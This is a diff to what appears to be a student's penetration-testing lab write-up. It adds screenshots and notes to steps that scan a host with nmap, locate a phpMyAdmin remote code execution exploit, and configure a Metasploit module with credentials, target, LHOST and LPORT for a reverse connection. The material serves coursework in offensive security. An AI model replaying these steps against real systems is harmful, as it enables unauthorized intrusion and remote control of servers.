@@ -86,6 +86,8 @@ Deliverable 1.  A screenshot showing your session information from your foothold
 cd week11
 sudo nmap 10.0.5.28 -sV -sC
 ```
+<img width="597" alt="Deliverable 2a" src="https://user-images.githubusercontent.com/60114072/204107701-9af82fe7-b67e-4e38-b914-759d466bf5f1.png">
+
 * Only port 80 is open
 * Apache httpd 2.4.52 is running on port 80
 * https://httpd.apache.org/download.cgi
@@ -95,19 +97,24 @@ sudo nmap 10.0.5.28 -sV -sC
 cd week11
 curl http://10.0.5.28/phpmyadmin
 ```
+<img width="590" alt="Deliverable 2b" src="https://user-images.githubusercontent.com/60114072/204107772-92028566-1f72-4ce6-a6e8-e234486bc1a2.png">
 
-* Went to exploitDB, found the following exploit 
+* Went to exploitDB, entered phpmyadmin in the search bar, found the following exploit 
 * https://www.exploit-db.com/exploits/50457
+<img width="980" alt="Deliverable 2c" src="https://user-images.githubusercontent.com/60114072/204107929-aeebaff8-0a73-4f14-9e69-cd5f1fea1f7e.png">
+
 * In kali
 ```
 * Terminal Window 3
 cd week11
 sudo msfconsole
+back (to exit out of the exploit you were in last time)
 search phpmyadmin
 info 6
 ```
 
-* info 6 screenshot
+* We selected info 6 because thats the exploit we found earlier, a remote code execution discovered in 2018
+<img width="764" alt="Deliverable 2d" src="https://user-images.githubusercontent.com/60114072/204108017-4e59a6d3-37dd-48dc-818e-98c780d0146f.png">
 
 ```
 * Terminal Window 3
@@ -118,7 +125,10 @@ set PASSWORD gandalfthewhite
 set RHOSTS 10.0.5.28
 set TARGETURI /phpmyadmin/index.php
 set LHOST 10.0.99.40 (do ip a in another terminal window, user wg0 address)
+set LPORT 4444
+show options
 save
 exploit
 ```
+<img width="760" alt="Deliverable 2e" src="https://user-images.githubusercontent.com/60114072/204108079-ecd4170f-d95b-419b-bf89-a5472316422e.png">
 
